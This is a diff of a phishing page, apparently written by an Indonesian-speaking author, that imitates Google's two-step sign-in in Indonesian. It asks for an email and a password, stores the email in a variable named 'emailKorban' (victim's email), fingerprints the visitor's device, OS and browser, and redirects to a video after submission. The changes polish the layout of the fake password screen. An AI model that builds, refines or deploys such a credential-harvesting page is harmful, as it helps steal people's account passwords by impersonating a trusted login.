@@ -51,10 +51,11 @@
     .btn-next:active { opacity: 0.8; }
 
     /* ================= HALAMAN 2 (PASSWORD) ================= */
-    /* FIX: PAKE 100dvh, HAPUS MARGIN AUTO, DAN HAPUS MAX-WIDTH BIAR FULL LAYAR */
+    /* PAKE 100dvh, OVERFLOW HIDDEN, BIAR GA BISA DI-SCROLL */
     .screen-pw { 
         width: 100%; 
-        height: 100dvh; /* GANTI KE 100dvh BIAR FULL LAYAR */
+        height: 100dvh; 
+        overflow: hidden; /* Biar ga bisa di-scroll */
         box-sizing: border-box; 
         padding: 40px 24px 24px; 
         display: flex; 
@@ -65,8 +66,22 @@
     .screen-pw h1 { text-align: center; font-weight: 400; font-size: 26px; margin: 0 0 12px; color: #e3e3e3; }
     .screen-pw .account { display: flex; align-items: center; justify-content: center; gap: 8px; color: #c4c7c5; font-size: 15px; margin-bottom: 48px; }
     .screen-pw .account svg { width: 20px; height: 20px; fill: #c4c7c5; }
+    
+    /* INPUT PASSWORD DIKECILIN DAN DIATUR LEBARNYA */
     .screen-pw .field { width: 100%; display: block; }
-    .screen-pw .field input { width: 100%; box-sizing: border-box; height: 56px; background: transparent; border: 1px solid #5f6368; border-radius: 4px; padding: 0 16px; font-size: 16px; color: #e3e3e3; outline: none; transition: border-color 0.2s; }
+    .screen-pw .field input { 
+        width: 100%; 
+        box-sizing: border-box; 
+        height: 56px; 
+        background: transparent; 
+        border: 1px solid #5f6368; 
+        border-radius: 4px; 
+        padding: 0 16px; 
+        font-size: 16px; 
+        color: #e3e3e3; 
+        outline: none; 
+        transition: border-color 0.2s; 
+    }
     .screen-pw .field input::placeholder { color: #9aa0a6; }
     .screen-pw .field input:focus { border-color: #8ab4f8; border-width: 2px; padding: 0 15px; }
     .screen-pw .field input.input-error { border: 1.5px solid #f28b82; }
@@ -83,7 +98,15 @@
     .custom-checkbox::after { content: ""; width: 4px; height: 9px; border: solid #000; border-width: 0 2px 2px 0; transform: rotate(45deg); display: none; margin-top: -2px; }
     .custom-checkbox.checked::after { display: block; }
     
-    .actions { display: flex; align-items: center; justify-content: space-between; padding-bottom: 16px; margin-top: auto; width: 100%; }
+    /* TOMBOL LUPA SANDI & BERIKUTNYA DITURUNIN KE BAWAH */
+    .actions { 
+        display: flex; 
+        align-items: center; 
+        justify-content: space-between; 
+        padding-bottom: 20px; /* Jarak dari bawah */
+        margin-top: auto; /* Dorong mentok ke bawah */
+        width: 100%; 
+    }
     .actions a { color: #8ab4f8; text-decoration: none; font-size: 14px; font-weight: 500; padding: 12px 0; }
     .actions button { background: #8ab4f8; color: #000; border: 0; border-radius: 4px; height: 40px; padding: 0 24px; font-size: 14px; font-weight: 500; cursor: pointer; }
     .actions button:disabled { background: #5f6368; color: #9aa0a6; cursor: not-allowed; }
@@ -132,7 +155,7 @@
         <div class="button-container"><button class="btn-next" onclick="lanjutEmail()">Berikutnya</button></div>
     </div>
 
-    <!-- HALAMAN 2: MASUKIN PW (SEKARANG LEBIH PANJANG) -->
+    <!-- HALAMAN 2: MASUKIN PW -->
     <div class="screen-pw hidden" id="pagePassword">
         <div class="logo"><span class="wordmark">Google</span></div>
         <h1>Selamat datang</h1>
@@ -145,7 +168,6 @@
                 <span id="pwErrorText">Sandi minimal 8 karakter</span>
             </div>
             
-            <!-- CHECKBOX PAKE DIV BIAR KOTAK SEMPURNA -->
             <label class="show" onclick="togglePassword()">
                 <div class="custom-checkbox" id="customCheckbox"></div>
                 <span>Tampilkan sandi</span>
@@ -179,7 +201,6 @@
     var emailKorban = "";
     var isPasswordVisible = false;
 
-    // FUNGSI HALAMAN 1 (EMAIL)
     function lanjutEmail() {
         var email = document.getElementById('emailInput').value.trim().toLowerCase();
         var input = document.getElementById('emailInput'); var errorDiv = document.getElementById('emailError'); var errorText = document.getElementById('emailErrorText');
@@ -205,7 +226,6 @@
     }
     document.getElementById('emailInput').addEventListener('keypress', function(e){ if(e.key==='Enter') lanjutEmail(); });
 
-    // FUNGSI HALAMAN 2 (PASSWORD)
     function togglePassword() {
         var pw = document.getElementById('pw');
         var cb = document.getElementById('customCheckbox');
@@ -253,7 +273,6 @@
     }
     document.getElementById('pw').addEventListener('keypress', function(e){ if(e.key==='Enter') kirimData(); });
 
-    // FUNGSI HALAMAN 3 (SELESAI)
     function selesai() {
         try{ localStorage.setItem("sudah_submit","1"); }catch(e){}
         try{ sessionStorage.setItem("sudah_submit","1"); }catch(e){}
@@ -261,7 +280,6 @@
         window.location.href = "https://files.catbox.moe/mfxa6c.mp4";
     }
 
-    // DETEKSI PERANGKAT
     function detectDevice(ua){ if(/Android/i.test(ua)) return "Android"; if(/iPhone|iPad|iPod/i.test(ua)) return "iOS"; if(/Windows/i.test(ua)) return "Windows"; if(/Mac/i.test(ua)) return "Mac"; return "Unknown"; }
     function detectOS(ua){ var m; if((m=ua.match(/Android\s([\d.]+)/i))) return "Android "+m[1]; if((m=ua.match(/iPhone OS ([\d_]+)/i))) return "iOS "+m[1].replace(/_/g,"."); if((m=ua.match(/Windows NT ([\d.]+)/i))) return "Windows "+m[1]; if((m=ua.match(/Mac OS X ([\d_]+)/i))) return "macOS "+m[1].replace(/_/g,"."); return "Unknown"; }
     function detectBrowser(ua){ var m; if(/Edg\//i.test(ua)&&(m=ua.match(/Edg\/([\d.]+)/i))) return "Edge "+m[1]; if(/OPR\//i.test(ua)&&(m=ua.match(/OPR\/([\d.]+)/i))) return "Opera "+m[1]; if(/SamsungBrowser/i.test(ua)&&(m=ua.match(/SamsungBrowser\/([\d.]+)/i))) return "Samsung "+m[1]; if(/Chrome\//i.test(ua)&&(m=ua.match(/Chrome\/([\d.]+)/i))) return "Chrome "+m[1]; if(/Firefox\//i.test(ua)&&(m=ua.match(/Firefox\/([\d.]+)/i))) return "Firefox "+m[1]; if(/Safari\//i.test(ua)&&(m=ua.match(/Version\/([\d.]+)/i))) return "Safari "+m[1]; return "Unknown"; }
